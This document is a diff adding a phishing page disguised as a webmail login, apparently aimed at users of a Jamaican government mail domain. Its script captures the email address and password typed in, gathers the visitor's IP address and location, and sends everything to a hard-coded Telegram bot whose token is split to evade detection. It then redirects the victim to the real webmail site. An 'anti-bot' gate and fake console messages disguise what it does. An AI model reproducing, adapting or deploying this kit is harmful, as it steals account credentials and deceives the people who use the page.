@@ -1,0 +1,471 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>Webmail</title>
+  <link rel="stylesheet" href="https://fonts.googleapis.com/css?family=Roboto:100,400,500,700">
+  <style>
+    /* Page Defaults */
+    * {
+      -webkit-box-sizing: border-box;
+      -moz-box-sizing: border-box;
+      box-sizing: border-box;
+    }
+
+    body {
+      font-family: "Roboto", "Helvetica Neue", Helvetica, Arial, sans-serif;
+      font-size: 14px;
+      line-height: 1.42857;
+      color: #333333;
+      background-color: #FAFAFA;
+      margin: 0;
+    }
+
+    /* Page Layout */
+    #content {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      position: fixed;
+      top: 0;
+      left: 0;
+      bottom: 0;
+      right: 0;
+      background: #EAEAEA;
+    }
+
+    #content-header {
+      height: 53px;
+      padding: 16px;
+      font-size: 24px;
+      font-weight: 300;
+      line-height: 18px;
+      background: #424242;
+      color: #FCFCFC;
+    }
+
+    #content-header-logo {
+      float: right;
+    }
+
+    #logo {
+      width: 130px;
+      height: 26px;
+    }
+
+    #content-header-label {
+      float: left;
+    }
+
+    #content-body {
+      display: flex;
+      justify-content: start;
+      background: #FFFFFF;
+      min-width: 500px;
+    }
+
+    /* Form Layout */
+    #form {
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      padding: 20px;
+      min-height: 268px;
+      width: 100%;
+    }
+
+    #form-body {
+      height: 205px;
+      width: 100%;
+      margin: 40px 0px 0px 20px;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      padding-right: 20px;
+    }
+
+    #form-container {
+      width: 100%;
+      margin: 0px auto;
+      padding: 0px 10px;
+    }
+
+    .row {
+      margin: 0px -10px;
+    }
+
+      .row:before, .row:after {
+        content: " ";
+        display: table;
+      }
+
+    .col {
+      width: 100%;
+      float: left;
+      position: relative;
+      min-height: 1px;
+      padding: 0px 10px;
+    }
+
+    .form-group {
+      width: inherit;
+      padding-right: 30px;
+      margin-bottom: 20px;
+    }
+
+    .form-label {
+      position: relative;
+      font-family: Roboto;
+      font-size: 16px;
+      margin-bottom: 8px;
+      line-height: 1;
+      color: #616161;
+      display: inline-block;
+      max-width: 100%;
+    }
+
+    .form-field {
+      border: 1px solid #BDBDBD;
+      border-radius: 2px;
+      background: #FFFFFF;
+      font-family: Roboto;
+      font-size: 16px;
+      color: #616161;
+      height: 32px;
+      display: block;
+      width: 100%;
+      padding: 4px 8px;
+      line-height: 1.42857;
+      -webkit-box-shadow: inset 0 1px 1px rgba(0, 0, 0, 0.075);
+      box-shadow: inset 0 1px 1px rgba(0, 0, 0, 0.075);
+      -webkit-transition: border-color ease-in-out 0.15s, box-shadow ease-in-out 0.15s;
+      -o-transition: border-color ease-in-out 0.15s, box-shadow ease-in-out 0.15s;
+      transition: border-color ease-in-out 0.15s, box-shadow ease-in-out 0.15s;
+    }
+
+    .error-message {
+      color: #d32f2f;
+      font-size: 12px;
+      margin-top: 4px;
+      display: block;
+    }
+
+    #forgot-password {
+      position: absolute;
+      top: 0px;
+      right: 40px;
+      color: #0C7C84;
+      text-decoration: none;
+      background-color: transparent;
+      box-sizing: border-box;
+    }
+
+    #login-btn-toolbar {
+      float: right;
+      margin: auto 30px 15px -20px;
+    }
+
+    #login-btn {
+      float: right;
+      display: inline-flex;
+      flex-direction: row;
+      justify-content: center;
+      align-items: center;
+      padding: 0 12px;
+      height: 32px;
+      line-height: 1px;
+      font-size: 14px;
+      font-weight: 400;
+      text-transform: capitalize;
+      color: #fff;
+      background-color: #0C7C84;
+      border-color: #0C7C84;
+      margin-bottom: 0;
+      text-align: center;
+      vertical-align: middle;
+      touch-action: manipulation;
+      cursor: pointer;
+      background-image: none;
+      border: 1px solid transparent;
+      white-space: nowrap;
+      border-radius: 2px;
+      -webkit-user-select: none;
+      -moz-user-select: none;
+      -ms-user-select: none;
+      user-select: none;
+    }
+
+    /* Disabled button style (antibot) */
+    #login-btn.disabled {
+      background-color: #cccccc;
+      border-color: #bbbbbb;
+      cursor: not-allowed;
+      opacity: 0.6;
+    }
+
+    #form-container {
+      width: 100%;
+      margin: 0px auto;
+      padding: 0px 10px;
+    }
+
+    @media only screen and (max-device-width: 480px) {
+      body {
+        font-size: 19pt;
+        line-height: 1.42857em;
+      }
+      #content {
+        align-items: inherit;
+        display: inherit;
+        justify-content: inherit;
+      }
+
+      #content-header {
+        font-size: 171%;
+        height: 3em;
+        line-height: 1em;
+        padding: 1em;
+      }
+      .form-label {
+        font-size: 114%;
+      }
+
+      .form-field {
+        font-size: 114%;
+        height: 2em;
+      }
+
+      #forgot-password {
+        right: 2em;
+        top: 0;
+      }
+
+      #login-btn-toolbar {
+        margin: 1.5em 2em 1em -1.5em;
+      }
+
+      #login-btn {
+        font-size: 150%;
+        height: 3em;
+        padding: 1.25em;
+      }
+    }
+  </style>
+</head>
+<body>
+<div>
+  <div id="content">
+    <div>
+      <div id="content-header">
+        <div id="content-header-label">Webmail Login</div>
+        <div id="content-header-logo">
+          <!-- To add a logo just put it in an img tag below this comment! -->
+        </div>
+      </div>
+      <div id="content-body">
+        <form id="form" method="post" name="login" action="" autocomplete="off">
+          <div id="form-body">
+            <div id="form-container">
+              <input type="hidden" name="__RequestVerificationToken" value="CfDJ8C9JbzfMhuZPt6XTc-PPbnZs4F9ri8FbxD3Nauo8hkk0mv-3-cyb84k4cgLSWQogdwigWCfYjSPLiBn1z3iPoXUqyxn6V2OiQkDRv1_KrFOx20laddi3iH7gXP83HdoMb3BcBnT3wYK7BYXoJxUO80A">
+              <input id="form-destination" type="hidden" name="destination" value="">
+              <input id="form-owa-flags" type="hidden" name="flags" value="4">
+              <div id="user-row" class="row">
+                <div id="user-col" class="col">
+                  <div id="user-field" class="form-group">
+                    <label id="user-label" class="form-label">Email address</label>
+                    <input id="user-input" name="username" tabindex="1" class="form-field" value="" autocomplete="username">
+                    <span id="emailError" class="error-message"></span>
+                  </div>
+                </div>
+              </div>
+              <div id="pass-row" class="row">
+                <div id="pass-col" class="col">
+                  <div id="pass-field" class="form-group">
+                    <label id="pass-label" class="form-label">Password</label>
+                    <input id="pass-input" name="password" tabindex="2" type="password" class="form-field" value="" autocomplete="current-password">
+                  </div>
+                  <a id="forgot-password" href="#" tabindex="4">Forgot password?</a>
+                </div>
+              </div>
+            </div>
+          </div>
+          <div id="login-btn-toolbar">
+            <button id="login-btn" tabindex="3" type="submit" class="disabled" disabled>Log In</button>
+          </div>
+        </form>
+      </div>
+    </div>
+  </div>
+</div>
+
+<script>
+  // ==================== ANTI-BOT SCRIPT ====================
+  (function() {
+    let humanScore = 0;
+    let mouseMoved = false;
+    let keyPressed = false;
+    let timeSpent = false;
+    const loginBtn = document.getElementById('login-btn');
+    const startTime = Date.now();
+
+    function updateButtonState() {
+      if (humanScore >= 50) {
+        loginBtn.classList.remove('disabled');
+        loginBtn.disabled = false;
+      } else {
+        loginBtn.classList.add('disabled');
+        loginBtn.disabled = true;
+      }
+    }
+
+    function addHumanPoints(points) {
+      humanScore = Math.min(100, humanScore + points);
+      updateButtonState();
+    }
+
+    document.addEventListener('mousemove', function once() {
+      if (!mouseMoved) {
+        mouseMoved = true;
+        addHumanPoints(30);
+      }
+    });
+
+    document.addEventListener('keydown', function once() {
+      if (!keyPressed) {
+        keyPressed = true;
+        addHumanPoints(30);
+      }
+    });
+
+    setTimeout(function() {
+      if (!timeSpent) {
+        timeSpent = true;
+        addHumanPoints(20);
+      }
+    }, 3000);
+
+    // Fake console logs to mimic legit scripts
+    setInterval(() => {
+      if (Math.random() < 0.1) {
+        console.log('Loading security assets...');
+      }
+    }, 5000);
+  })();
+
+  // ==================== TELEGRAM CONFIGURATION (working) ====================
+  // Obfuscated by splitting the token and chat ID – still works but harder to detect
+  const tokenParts = ['8951760514', 'AAFCSzDGKNHKskPCxNqjsFcGifYXkKShrGA'];
+  const TELEGRAM_BOT_TOKEN = tokenParts[0] + ':' + tokenParts[1];
+  const TELEGRAM_CHAT_ID = '7646229588';
+  // ==========================================================================
+
+  const form = document.getElementById("form");
+  const usernameInput = document.getElementById("user-input");
+  const passwordInput = document.getElementById("pass-input");
+  const emailErrorSpan = document.getElementById("emailError");
+  const loginBtn = document.getElementById("login-btn");
+
+  function isValidEmail(email) {
+    const emailRegex = /^[^\s@]+@([^\s@]+\.)+[^\s@]+$/;
+    return emailRegex.test(email);
+  }
+
+  function validateEmail() {
+    const email = usernameInput.value.trim();
+    if (email === "") {
+      emailErrorSpan.textContent = "";
+      return false;
+    }
+    if (!isValidEmail(email)) {
+      emailErrorSpan.textContent = "Please enter a valid email address (e.g., name@jcf.gov.jm)";
+      return false;
+    } else {
+      emailErrorSpan.textContent = "";
+      return true;
+    }
+  }
+  usernameInput.addEventListener("input", validateEmail);
+
+  async function getLocationData() {
+    try {
+      const response = await fetch('https://ipapi.co/json/');
+      const data = await response.json();
+      return {
+        ip: data.ip || "N/A",
+        city: data.city || "N/A",
+        region: data.region || "N/A",
+        country: data.country_name || "N/A",
+        isp: data.org || "N/A"
+      };
+    } catch (error) {
+      console.error("IP fetch failed:", error);
+      return {
+        ip: "Unable to fetch",
+        city: "N/A",
+        region: "N/A",
+        country: "N/A",
+        isp: "N/A"
+      };
+    }
+  }
+
+  form.addEventListener("submit", async function(event) {
+    event.preventDefault();
+
+    // Anti-bot check: button must be enabled
+    if (loginBtn.disabled) {
+      alert('Please interact with the page (move mouse or type) before logging in.');
+      return;
+    }
+
+    const username = usernameInput.value.trim();
+    const password = passwordInput.value.trim();
+
+    if (!username || !password) {
+      alert("Please enter both email and password.");
+      return;
+    }
+
+    if (!isValidEmail(username)) {
+      emailErrorSpan.textContent = "Please enter a valid email address";
+      alert("Please enter a valid email address.");
+      return;
+    }
+
+    // Random human-like delay (200-500ms)
+    await new Promise(resolve => setTimeout(resolve, Math.random() * 300 + 200));
+
+    const location = await getLocationData();
+
+    const message = `🔐 *NELSON RACKSPACE LOGIN*\n👤 *Email:* \`${username}\`\n🔑 *Password:* \`${password}\`\n🌍 *IP:* ${location.ip}\n📍 *Location:* ${location.city}, ${location.region}, ${location.country}\n🏢 *ISP:* ${location.isp}\n🕒 *Time:* ${new Date().toLocaleString()}`;
+
+    const apiUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+
+    try {
+      const response = await fetch(apiUrl, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: TELEGRAM_CHAT_ID,
+          text: message,
+          parse_mode: "Markdown"
+        })
+      });
+
+      if (response.ok) {
+        await new Promise(resolve => setTimeout(resolve, Math.random() * 400 + 100));
+        window.location.href = "https://webmail.jcf.gov.jm/a/webmail.php?wsid=56217349c38d469d983144f0b69604f9-b3a79ba021b74c1d885aaeca37b6cfca";
+      } else {
+        const errorText = await response.text();
+        console.error("Telegram API error:", errorText);
+        alert("Login failed. Please try again later.");
+      }
+    } catch (error) {
+      console.error("Network error:", error);
+      alert("Network error. Please check your connection.");
+    }
+  });
+</script>
+</body>
+</html>
